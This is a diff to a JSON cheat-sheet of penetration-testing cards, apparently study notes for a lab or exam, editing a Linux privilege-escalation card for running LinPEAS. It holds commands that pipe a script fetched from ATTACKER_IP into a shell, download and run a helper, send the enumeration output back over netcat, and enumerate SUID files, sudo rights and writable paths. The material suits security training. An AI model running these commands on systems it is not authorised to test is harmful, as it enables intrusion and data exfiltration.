@@ -12111,7 +12111,7 @@
   "id": "v3-sa-28",
   "phase": "Standalone: Linux Privilege Escalation",
   "title": "Run LinPEAS / linux-smart-enumeration",
-  "description": "Automated enumeration catches things manual checks miss. Transfer LinPEAS to the target and review output carefully — highlighted items are most interesting.",
+  "description": "Automated enumeration catches what the manual checks miss. Serve linPEAS from Kali, run it on the target into a file, bring the file back and read it with peasread. The situational-awareness card has the manual context; this one is the script and the read.",
   "commands": [
    {
     "cmd": "echo '=== SUDO ===' && sudo -l 2>/dev/null; echo '=== SUID ===' && find / -perm -4000 -type f 2>/dev/null; echo '=== CAPS ===' && getcap -r / 2>/dev/null; echo '=== CRON ===' && cat /etc/crontab 2>/dev/null; ls -la /etc/cron.d/ 2>/dev/null; echo '=== INTERNAL ===' && ss -tulnp 2>/dev/null | grep 127; echo '=== USERS ===' && grep sh$ /etc/passwd",
@@ -12127,8 +12127,8 @@
     "explanation": "Fetch LinPEAS to /tmp, run it, and keep the output in a file. The saved copy is the point: LinPEAS prints far more than fits in a scrollback buffer"
    },
    {
-    "cmd": "nc -w 3 ATTACKER_IP 9001 < /tmp/linpeas-output.txt",
-    "explanation": "On the target, after the run: send the saved output back. Kali listens first with the next command; then ls -lh the file on Kali to check the size before you read it"
+    "cmd": "mkdir -p ~/evil && nc -lvnp 9001 > ~/evil/linpeas-output.txt",
+    "explanation": "[KALI] Before the transfer: listen for the capture and write it where peasread reads it. Leave it running, then send from the target with the next step"
    }
   ],
   "links": [
@@ -12206,28 +12206,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "mkdir -p ~/evil && nc -lvnp 9001 > ~/evil/linpeas-output.txt",
-    "explanation": "[KALI] Listener for the transfer, run before the target-side nc. Writes the file where the next step reads it"
+    "cmd": "nc -w 3 ATTACKER_IP 9001 < /tmp/linpeas-output.txt",
+    "explanation": "On the target, after the run: send the saved output back. Kali listens first with the next command; then ls -lh the file on Kali to check the size before you read it"
    },
    {
     "cmd": "cd ~/evil && peasread linpeas-output.txt && xdg-open linpeas-output.html",
     "explanation": "[KALI] Read it with your parser: CHECK THESE FIRST lists the usual ways up with the next command, kernel CVEs last. It writes the clean text, JSON and an offline HTML report beside the capture; peasread replaces peas2json.py and json2html.py"
-   },
-   {
-    "cmd": "cat /etc/group; groups; id",
-    "explanation": "Group membership decides several privesc paths on its own - disk, adm, lxd, docker, shadow - and it is one line"
-   },
-   {
-    "cmd": "ip a; routel; ss -anp; cat /etc/fstab; lsblk; lsmod",
-    "explanation": "Interfaces, routes, listening sockets, mounts and loaded modules - a second subnet here is a pivot"
-   },
-   {
-    "cmd": "find / -writable -type d 2>/dev/null | grep -vE \"^/proc|^/sys\"",
-    "explanation": "Writable directories, which is where a cron job or a PATH hijack becomes possible"
-   },
-   {
-    "cmd": "unix-privesc-check standard | grep -i warning",
-    "explanation": "A second opinion with different checks from linpeas, warnings only. Copy /usr/bin/unix-privesc-check from Kali into ~/serve to transfer it"
    },
    {
     "cmd": "curl -s http://ATTACKER_IP/linpeas.sh | sh | tee /tmp/linpeas-output.txt",
@@ -12236,6 +12220,10 @@
    {
     "cmd": "wget http://ATTACKER_IP/markpeas.py -O /tmp/mp.py && python3 /tmp/mp.py --auto --exam",
     "explanation": "Your own privesc enumeration beside linPEAS: confidence tiers and the GTFOBins payload per hit. Staged in ~/serve already"
+   },
+   {
+    "cmd": "unix-privesc-check standard | grep -i warning",
+    "explanation": "A second opinion with different checks from linpeas, warnings only. Copy /usr/bin/unix-privesc-check from Kali into ~/serve to transfer it"
    }
   ],
   "seeAlso": [
@@ -12245,7 +12233,8 @@
     "why": "the output, section by section, routed to its card"
    }
   ],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
+  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
+  "workflow": true
  },
  {
   "id": "v4-lpe-read",
